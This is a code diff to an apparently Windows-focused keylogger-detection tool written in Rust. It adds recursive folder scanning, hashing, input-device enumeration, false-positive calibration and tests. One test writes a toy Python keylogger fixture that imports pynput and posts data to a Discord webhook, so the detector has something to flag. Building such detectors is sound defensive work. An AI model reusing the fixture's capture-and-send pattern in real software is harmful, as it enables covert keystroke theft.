@@ -1,11 +1,13 @@
+use crate::actions::compute_sha256_file;
 use crate::detector::pe_analyzer::{
     analyze_binary_file, analyze_cmdline_and_scripts, analyze_pe_imports_quick,
 };
 use crate::models::{
-    AllowlistConfig, Evidence, LoadedModuleInfo, NetworkConnection, PeAnalysisSummary,
-    PersistenceEntry, PersistenceKind, ProcessFinding, RiskLevel, ScanProgress, ScanReport,
-    SignatureStatus,
+    AllowlistConfig, Evidence, FileScanItem, FileScanProgress, LoadedModuleInfo,
+    NetworkConnection, PeAnalysisSummary, PersistenceEntry, PersistenceKind, ProcessFinding,
+    RiskLevel, ScanProgress, ScanReport, SignatureStatus,
 };
+use crate::win32::devices::enumerate_keyboard_devices;
 use crate::win32::drivers::audit_kernel_drivers;
 use crate::win32::network::get_connections_by_pid;
 use crate::win32::persistence::{collect_persistence_items, RawPersistenceItem};
@@ -74,8 +76,22 @@ const KNOWN_JIT_PROCESSES: &[&str] = &[
     "whatsapp.exe",
     "telegram.exe",
     "epicgameslauncher.exe",
+    "epicwebhelper.exe",
+    "steam.exe",
+    "battle.net.exe",
     "nvidia overlay.exe",
+    "nvidia share.exe",
     "overlay.exe",
+    "obs64.exe",
+    "zen.exe",
+    "arc.exe",
+    "opera_gx.exe",
+    "vlc.exe",
+    "mpv.exe",
+    "zoom.exe",
+    "blender.exe",
+    "unity.exe",
+    "godot.exe",
 ];
 
 pub fn run_full_scan<F>(
@@ -166,10 +182,11 @@ where
     persistence_entries.sort_by(|a, b| b.risk_score.cmp(&a.risk_score).then_with(|| a.name.cmp(&b.name)));
 
     on_progress(ScanProgress {
-        stage: "Auditing kernel keyboard/HID filter drivers...".to_string(),
+        stage: "Auditing kernel keyboard/HID filter drivers & input devices...".to_string(),
         fraction: 0.92,
     });
     let (drivers, total_drivers_scanned) = audit_kernel_drivers();
+    let input_devices = enumerate_keyboard_devices();
 
     on_progress(ScanProgress {
         stage: "Finalizing scan report...".to_string(),
@@ -183,6 +200,7 @@ where
         processes: process_findings,
         drivers,
         persistence: persistence_entries,
+        input_devices,
         clipboard,
         hook_probe: None,
         total_processes_scanned: total_procs,
@@ -551,8 +569,11 @@ pub fn evaluate_process(
         if is_windows_system_dir(mod_path) {
             continue;
         }
-        // Check if DLL is outside the process's own directory (classic global hook / DLL injection pattern!)
-        let same_dir = !exe_dir.is_empty() && mod_lower.starts_with(&exe_dir);
+        if allowlist.is_trusted(mod_path, "") {
+            continue;
+        }
+        // Check if DLL is outside the process's own application directory (classic global hook / DLL injection pattern!)
+        let same_dir = is_same_app_bundle(&exe_dir, &mod_lower);
         let in_user_writable = is_user_writable_location(mod_path);
 
         if !same_dir || in_user_writable {
@@ -660,14 +681,22 @@ pub fn evaluate_process(
         });
     }
 
-    // --- Legitimate Signed App Calibration (Prevent False Positives) ---
-    // Validly signed Microsoft or third-party utilities (e.g. PowerToys, Logitech, NVIDIA, Steam, browsers)
-    // commonly use keyboard hooks for hotkeys/overlays even when running in the tray without a main window.
-    // Never alarm on them unless there is an actual hard threat indicator (injection, script keylogger,
-    // exfiltration endpoint, explicit keylogger framework string, or tampered signature).
+    // --- Legitimate Signed App & Interactive Desktop GUI Calibration (Prevent False Positives) ---
+    // 1. Validly signed Microsoft or third-party utilities (e.g. PowerToys, Logitech, NVIDIA, Steam, browsers)
+    //    commonly use keyboard hooks for hotkeys/overlays even when running in the tray without a main window.
+    //    Never alarm on them unless there is an actual hard threat indicator (injection, script keylogger,
+    //    exfiltration endpoint, explicit keylogger framework string, or tampered signature).
+    // 2. Unsigned interactive desktop GUI apps / indie games / local dev builds (winit, SDL2, GLFW, Qt, Unity)
+    //    that have a visible window legitimately import GetAsyncKeyState / GetKeyboardState / ToUnicode /
+    //    RegisterRawInputDevices (WITHOUT RIDEV_INPUTSINK). If there is NO global hook, NO RIDEV_INPUTSINK,
+    //    NO script/exfil/injection/persistence/masquerading, cap to Low (informational) so local apps never false-positive!
     let has_explicit_keylogger_sig = pe_summary.matched_signatures.iter().any(|s| {
         s.contains("Keyword:") || s.contains("Python:") || s.contains("Log format:")
     });
+    let has_global_set_hook = pe_summary
+        .hook_apis
+        .iter()
+        .any(|a| a.starts_with("SetWindowsHookEx"));
     let has_hard_threat_indicator = is_masquerading
         || !pe_summary.script_matches.is_empty()
         || !pe_summary.exfil_indicators.is_empty()
@@ -681,6 +710,16 @@ pub fn evaluate_process(
         evidence.clear();
     } else if signature.is_valid() && !has_hard_threat_indicator && score > 18 {
         score = 18;
+    } else if has_visible_window
+        && !has_hard_threat_indicator
+        && !has_global_set_hook
+        && !pe_summary.has_input_sink_pattern
+        && !persisted_paths.contains(&path_lower)
+        && suspicious_port_conns.is_empty()
+        && raw.unbacked_rwx_regions == 0
+        && score > 24
+    {
+        score = 24;
     }
 
     let final_score = if is_trusted_by_user {
@@ -741,6 +780,29 @@ fn evaluate_persistence_item(
         .map(|n| n.to_string_lossy().into_owned())
         .unwrap_or_default();
     analyze_cmdline_and_scripts(&exe_name, &item.raw_value, &mut pe);
+
+    let is_windows_apps_alias = item
+        .target_path
+        .to_ascii_lowercase()
+        .contains("\\appdata\\local\\microsoft\\windowsapps\\");
+    if is_windows_apps_alias && matches!(sig, SignatureStatus::Unsigned | SignatureStatus::Unknown) {
+        return PersistenceEntry {
+            id: item.id,
+            location: item.location,
+            source_kind: item.kind,
+            name: item.name,
+            raw_value: item.raw_value,
+            target_path: item.target_path,
+            signature: SignatureStatus::MicrosoftSigned {
+                publisher: "Windows Store App Alias".to_string(),
+            },
+            risk_score: 0,
+            risk_level: RiskLevel::Safe,
+            evidence: Vec::new(),
+            summary: "Windows Store (MSIX) app execution alias.".to_string(),
+            is_trusted_by_user: false,
+        };
+    }
 
     if allowlist.is_trusted(&item.target_path, &file_res.blake3_hash) {
         return PersistenceEntry {
@@ -929,35 +991,220 @@ fn build_process_summary(
     }
 }
 
+/// Checks whether `mod_lower` resides inside the same application directory tree as `exe_dir`
+/// (including sibling folders like `App\bin\app.exe` loading `App\lib\foo.dll`), while rejecting
+/// shared generic folders like `Temp`, `Downloads`, `Desktop`, or `AppData\Local`.
+fn is_same_app_bundle(exe_dir: &str, mod_lower: &str) -> bool {
+    if exe_dir.is_empty() {
+        return false;
+    }
+    if mod_lower.starts_with(exe_dir) {
+        return true;
+    }
+    if let Some(parent) = Path::new(exe_dir).parent() {
+        let p_str = parent.to_string_lossy().to_ascii_lowercase();
+        let is_generic_root = p_str.len() <= 3
+            || p_str.ends_with("\\temp")
+            || p_str.ends_with("\\tmp")
+            || p_str.ends_with("\\downloads")
+            || p_str.ends_with("\\desktop")
+            || p_str.ends_with("\\documents")
+            || p_str.ends_with("\\appdata\\local")
+            || p_str.ends_with("\\appdata\\roaming")
+            || p_str.ends_with("\\programdata")
+            || p_str.ends_with("\\program files")
+            || p_str.ends_with("\\program files (x86)")
+            || p_str.ends_with("\\users\\public");
+        if !is_generic_root && mod_lower.starts_with(&p_str) {
+            return true;
+        }
+    }
+    false
+}
+
 /// Helper used by tests and CLI to score an arbitrary standalone file (binary or script) directly.
 pub fn scan_single_file(path: &str) -> (u32, RiskLevel, Vec<Evidence>, PeAnalysisSummary) {
+    let item = scan_single_file_detailed(path, &AllowlistConfig::default());
+    (item.risk_score, item.risk_level, item.evidence, item.pe_summary)
+}
+
+/// Inspects a single binary or script file on disk and returns a full `FileScanItem`.
+pub fn scan_single_file_detailed(path: &str, allowlist: &AllowlistConfig) -> FileScanItem {
+    let p = Path::new(path);
+    let file_name = p
+        .file_name()
+        .map(|n| n.to_string_lossy().into_owned())
+        .unwrap_or_else(|| path.to_string());
+    let file_size = std::fs::metadata(p).map(|m| m.len()).unwrap_or(0);
+
+    // Self-detection guard: avoid flagging SolusVeil's own binary for its embedded detection signatures
+    if let Ok(cur_exe) = std::env::current_exe() {
+        if cur_exe.to_string_lossy().eq_ignore_ascii_case(path) {
+            let sha256_hash = compute_sha256_file(path);
+            let cached = analyze_binary_file(path, false);
+            return FileScanItem {
+                path: path.to_string(),
+                file_name,
+                file_size,
+                blake3_hash: cached.blake3_hash,
+                sha256_hash,
+                signature: verify_file_signature(path),
+                risk_score: 0,
+                risk_level: RiskLevel::Safe,
+                summary: "SolusVeil executable (self-verified; skipped internal detection pattern strings).".to_string(),
+                evidence: Vec::new(),
+                pe_summary: PeAnalysisSummary::default(),
+                is_trusted_by_user: true,
+                scanned_at: current_timestamp(),
+            };
+        }
+    }
+
+    let ext = p
+        .extension()
+        .and_then(|e| e.to_str())
+        .unwrap_or("")
+        .to_ascii_lowercase();
+
+    // For script files (.py, .pyw, .ps1, .vbs, .js, .ahk, .bat, .cmd), simulate interpreter invocation
+    // so `analyze_cmdline_and_scripts` inspects the script contents properly.
+    let (synth_name, synth_cmdline) = match ext.as_str() {
+        "py" | "pyw" => ("pythonw.exe".to_string(), format!("pythonw.exe \"{}\"", path)),
+        "ps1" => ("powershell.exe".to_string(), format!("powershell.exe -File \"{}\"", path)),
+        "vbs" | "js" => ("wscript.exe".to_string(), format!("wscript.exe \"{}\"", path)),
+        "ahk" => ("AutoHotkey.exe".to_string(), format!("AutoHotkey.exe \"{}\"", path)),
+        "bat" | "cmd" => ("cmd.exe".to_string(), format!("cmd.exe /c \"{}\"", path)),
+        _ => (file_name.clone(), path.to_string()),
+    };
+
     let raw = RawProcessInfo {
-        pid: 99999,
+        pid: 0,
         parent_pid: 0,
-        name: Path::new(path)
-            .file_name()
-            .map(|n| n.to_string_lossy().into_owned())
-            .unwrap_or_default(),
+        name: synth_name,
         path: path.to_string(),
-        command_line: path.to_string(),
+        command_line: synth_cmdline,
         modules: Vec::new(),
         unbacked_rwx_regions: 0,
         is_elevated_or_protected: false,
     };
+
     let finding = evaluate_process(
         &raw,
         false,
         Vec::new(),
         false,
         &HashSet::new(),
-        &AllowlistConfig::default(),
+        allowlist,
     );
-    (
-        finding.risk_score,
-        finding.risk_level,
-        finding.evidence,
-        finding.pe_summary,
-    )
+
+    let sha256_hash = compute_sha256_file(path);
+
+    FileScanItem {
+        path: path.to_string(),
+        file_name,
+        file_size,
+        blake3_hash: finding.blake3_hash,
+        sha256_hash,
+        signature: finding.signature,
+        risk_score: finding.risk_score,
+        risk_level: finding.risk_level,
+        summary: finding.summary,
+        evidence: finding.evidence,
+        pe_summary: finding.pe_summary,
+        is_trusted_by_user: finding.is_trusted_by_user,
+        scanned_at: current_timestamp(),
+    }
+}
+
+const SCANNABLE_EXTENSIONS: &[&str] = &[
+    "exe", "dll", "scr", "sys", "com", "py", "pyw", "ps1", "vbs", "js", "ahk", "bat", "cmd",
+];
+
+/// Scans a single file or recursively scans executables, DLLs, and scripts inside a folder (up to 400 files).
+pub fn scan_path_recursive<F>(
+    target: &str,
+    allowlist: &AllowlistConfig,
+    mut on_progress: F,
+) -> Vec<FileScanItem>
+where
+    F: FnMut(FileScanProgress),
+{
+    let root = Path::new(target);
+    if root.is_file() {
+        on_progress(FileScanProgress {
+            scanned: 0,
+            total: 1,
+            current_file: root
+                .file_name()
+                .map(|n| n.to_string_lossy().into_owned())
+                .unwrap_or_else(|| target.to_string()),
+        });
+        let item = scan_single_file_detailed(target, allowlist);
+        on_progress(FileScanProgress {
+            scanned: 1,
+            total: 1,
+            current_file: item.file_name.clone(),
+        });
+        return vec![item];
+    }
+
+    if !root.is_dir() {
+        return Vec::new();
+    }
+
+    let mut targets: Vec<String> = Vec::new();
+    for entry in walkdir::WalkDir::new(root)
+        .max_depth(4)
+        .follow_links(false)
+        .into_iter()
+        .flatten()
+    {
+        if !entry.file_type().is_file() {
+            continue;
+        }
+        let ext = entry
+            .path()
+            .extension()
+            .and_then(|e| e.to_str())
+            .unwrap_or("")
+            .to_ascii_lowercase();
+        if SCANNABLE_EXTENSIONS.contains(&ext.as_str()) {
+            targets.push(entry.path().to_string_lossy().into_owned());
+            if targets.len() >= 400 {
+                break;
+            }
+        }
+    }
+
+    let total = targets.len();
+    let mut results = Vec::with_capacity(total);
+    for (idx, file_path) in targets.iter().enumerate() {
+        let fname = Path::new(file_path)
+            .file_name()
+            .map(|n| n.to_string_lossy().into_owned())
+            .unwrap_or_else(|| file_path.clone());
+        on_progress(FileScanProgress {
+            scanned: idx,
+            total,
+            current_file: fname,
+        });
+        results.push(scan_single_file_detailed(file_path, allowlist));
+    }
+
+    results.sort_by(|a, b| {
+        a.is_trusted_by_user
+            .cmp(&b.is_trusted_by_user)
+            .then_with(|| b.risk_score.cmp(&a.risk_score))
+            .then_with(|| a.file_name.to_ascii_lowercase().cmp(&b.file_name.to_ascii_lowercase()))
+    });
+
+    on_progress(FileScanProgress {
+        scanned: total,
+        total,
+        current_file: "Done".to_string(),
+    });
+
+    results
 }
 
 #[cfg(test)]
@@ -967,7 +1214,7 @@ mod tests {
 
     #[test]
     fn detects_hidden_python_pynput_keylogger_with_webhook() {
-        let dir = std::env::temp_dir().join("keyguard_test_py");
+        let dir = std::env::temp_dir().join("solusveil_test_py");
         let _ = fs::create_dir_all(&dir);
         let script = dir.join("update_helper.pyw");
         fs::write(
@@ -1090,6 +1337,73 @@ mod tests {
                 finding.evidence
             );
         }
+    }
+
+    #[test]
+    fn recursive_folder_scan_detects_malicious_script_and_computes_sha256() {
+        let dir = std::env::temp_dir().join("solusveil_test_folder_scan");
+        let _ = fs::remove_dir_all(&dir);
+        let _ = fs::create_dir_all(&dir);
+
+        let bad_script = dir.join("logger.pyw");
+        fs::write(
+            &bad_script,
+            "from pynput.keyboard import Listener\nimport requests\nrequests.post('https://discord.com/api/webhooks/1/a', data={'k':'x'})\n",
+        )
+        .unwrap();
+
+        let clean_script = dir.join("hello.py");
+        fs::write(&clean_script, "print('hello world')\n").unwrap();
+
+        let results = scan_path_recursive(
+            &dir.to_string_lossy(),
+            &AllowlistConfig::default(),
+            |_| {},
+        );
+        let _ = fs::remove_dir_all(&dir);
+
+        assert_eq!(results.len(), 2);
+        // Sorted by risk descending, so logger.pyw is first
+        assert_eq!(results[0].file_name, "logger.pyw");
+        assert!(results[0].risk_level >= RiskLevel::High);
+        assert_eq!(results[0].sha256_hash.len(), 64);
+        assert_eq!(results[1].file_name, "hello.py");
+        assert_eq!(results[1].risk_level, RiskLevel::Safe);
+    }
+
+    #[test]
+    fn same_app_bundle_allows_sibling_dirs_but_blocks_generic_roots() {
+        assert!(is_same_app_bundle(
+            "c:\\users\\pc\\myapp\\bin",
+            "c:\\users\\pc\\myapp\\lib\\helper.dll"
+        ));
+        assert!(!is_same_app_bundle(
+            "c:\\users\\pc\\downloads\\sub",
+            "c:\\users\\pc\\downloads\\other\\evil.dll"
+        ));
+        assert!(!is_same_app_bundle(
+            "c:\\windows\\system32",
+            "c:\\users\\pc\\appdata\\local\\temp\\hook.dll"
+        ));
+    }
+
+    #[test]
+    fn benign_python_script_stays_safe() {
+        let dir = std::env::temp_dir().join("solusveil_test_benign_py");
+        let _ = fs::remove_dir_all(&dir);
+        let _ = fs::create_dir_all(&dir);
+        let script = dir.join("calc.py");
+        fs::write(&script, "x = sum(range(100))\nprint('keylogger docs example', x)\n").unwrap();
+
+        let item = scan_single_file_detailed(&script.to_string_lossy(), &AllowlistConfig::default());
+        let _ = fs::remove_dir_all(&dir);
+        assert_eq!(
+            item.risk_level,
+            RiskLevel::Safe,
+            "Benign script mentioning 'keylogger' in text should stay Safe, got {:?} ({:?})",
+            item.risk_level,
+            item.evidence
+        );
     }
 
     fn test_b64(data: &[u8]) -> String {
